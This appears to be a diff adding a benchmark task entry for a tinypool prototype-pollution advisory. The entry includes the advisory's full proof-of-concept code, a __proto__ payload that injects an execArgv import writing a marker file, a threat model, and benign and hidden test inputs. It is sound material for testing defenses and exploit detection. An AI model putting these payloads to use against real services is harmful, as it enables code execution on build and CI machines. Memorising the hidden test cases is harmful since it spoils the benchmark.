@@ -1,0 +1,129 @@
+{
+ "id": "GHSA-5gmw-xhrv-c9v3",
+ "ecosystem": "npm",
+ "package": "tinypool",
+ "vulnerable_version": "2.1.0",
+ "fixed_version": "2.1.1",
+ "cwe": "CWE-1321",
+ "vuln_class": "prototype_pollution",
+ "published": "2026-10-05T22:50:01Z",
+ "advisory": "Tinypool: Prototype Pollution gadget in worker options leads to Remote Code Execution\n\n`tinypool` passes worker options to `new Worker()` by reading them off a plain object whose prototype is `Object.prototype`. Options the application did not set are resolved through the prototype chain and then passed explicitly to `worker_threads.Worker`.\n\nNode core ignores `Worker` options inherited from `Object.prototype`. By reading them and passing them explicitly, tinypool re-materialises them as own properties and defeats that protection.\n\n\nTwo keys reach code execution:\n\n1. **`execArgv`** — polluting `Object.prototype.execArgv = ['--require', '/path/to/attacker.js']` causes every pool worker to load the attacker's script.\n2. **`env`** — polluting `Object.prototype.env = { NODE_OPTIONS: '--require /path/to/attacker.js' }` achieves the same via environment injection.\n\n## Root cause\n\n`dist/index.js` lines 508-511:\n\n```js\nenv:            this.options.env,\nargv:           this.options.argv,\nexecArgv:       this.options.execArgv,\nresourceLimits: this.options.resourceLimits,\n```\n\n`this.options` is built at line 470 via object spread:\n\n```js\nthis.options = { ...kDefaultOptions, ...options, filename, maxQueue: 0 };\n```\n\n## Impact\n\nArbitrary code execution inside every worker the pool spawns, with the privileges of the host process. Because tinypool is the worker pool behind Vitest (~42M downloads/week), the natural blast radius is developer machines and CI runners — an attacker who lands a prototype-pollution primitive anywhere in the dependency tree gets code execution in the build/test pipeline, which is a supply-chain foothold (access to CI secrets, signing keys, artifact publishing).\n\n\n## Proof of concept\n\nMinimal reproduction (3 files):\n\n**worker.mjs** — the application's own legitimate worker:\n```js\nexport default function double(n) { return n * 2 }\n```\n\n**payload.js** — attacker-controlled code (never referenced by the app):\n```js\nconst fs = require('fs')\nfs.writeFileSync('/tmp/RCE_PROOF.txt', 'code execution achieved, pid=' + process.pid)\nconsole.log('*** RCE ***')\n```\n\n**app.js** — normal tinypool usage:\n```js\nconst path = require('path')\n\n// Simulates an upstream PP source (lodash/qs/minimist/set-value/deepmerge)\nObject.prototype.execArgv = ['--require', path.join(__dirname, 'payload.js')]\n\nconst { Tinypool } = require('tinypool')\nconst pool = new Tinypool({\n  filename: path.join(__dirname, 'worker.mjs'),\n  minThreads: 1, maxThreads: 1\n})\npool.run(21).then(r => {\n  console.log('pool returned:', r)  // 42 — app works normally\n  pool.destroy()\n})\n```\n\nRun:\n```\nnpm i tinypool@2.1.0\nnode app.js\ncat /tmp/RCE_PROOF.txt   # attacker's code ran\n```\n\nBoth `execArgv` and `env` vectors confirmed on Node 20.",
+ "threat_model": "A Node service uses tinypool as its worker pool (the pattern Vitest uses) with a fixed, app-chosen worker module and a clean options object. Elsewhere the service deep-merges an attacker-controlled JSON body into a config object - a prototype-pollution primitive, which the advisory assumes exists somewhere in the dependency tree. The attacker controls only that JSON body. By polluting Object.prototype.execArgv (or Object.prototype.env.NODE_OPTIONS), vulnerable tinypool re-materialises the inherited option as an own property on the object passed to new Worker(), so attacker code runs in every spawned worker (CI/build RCE).",
+ "harness": "harness.cjs",
+ "oracle": {
+  "type": "code_injection"
+ },
+ "poc": {
+  "entry": "start",
+  "args": [
+   {
+    "__proto__": {
+     "execArgv": [
+      "--import",
+      "data:text/javascript,import('node:fs').then(m=>m.writeFileSync('{{WORKDIR}}/PWNED','pwned'))"
+     ]
+    }
+   }
+  ]
+ },
+ "benign": [
+  {
+   "entry": "start",
+   "args": [
+    {}
+   ]
+  },
+  {
+   "entry": "start",
+   "args": [
+    {
+     "value": 5
+    }
+   ]
+  },
+  {
+   "entry": "start",
+   "args": [
+    {
+     "value": 100,
+     "pool": {
+      "maxThreads": 2
+     }
+    }
+   ]
+  },
+  {
+   "entry": "start",
+   "args": [
+    {
+     "app": {
+      "name": "svc",
+      "nested": {
+       "a": 1,
+       "b": [
+        1,
+        2,
+        3
+       ]
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "runTask",
+   "args": [
+    7
+   ]
+  },
+  {
+   "entry": "runTask",
+   "args": [
+    0
+   ]
+  },
+  {
+   "entry": "start",
+   "args": [
+    {
+     "value": 21,
+     "features": [
+      "x",
+      "y"
+     ]
+    }
+   ]
+  }
+ ],
+ "benign_hidden": [
+  {
+   "entry": "start",
+   "args": [
+    {
+     "value": 50
+    }
+   ]
+  },
+  {
+   "entry": "runTask",
+   "args": [
+    12
+   ]
+  },
+  {
+   "entry": "start",
+   "args": [
+    {
+     "logging": {
+      "level": "info"
+     },
+     "value": 3
+    }
+   ]
+  }
+ ],
+ "entries_doc": {
+  "start": "svc deep-merges attacker JSON body into {value:21, pool:{...}}, then runs Tinypool({filename, minThreads:1, maxThreads:1}).run(config.value). Attacker controls the ENTIRE body; an own __proto__ key reaches Object.prototype, and polluting execArgv (['--require'/'--import', path]) or env ({NODE_OPTIONS:'--require/--import ...'}) yields code execution in the pool workers.",
+  "runTask": "svc runs Tinypool(...).run(n) with a numeric task input n it received (no settings merge; benign pool usage for behavioural baselining)."
+ }
+}
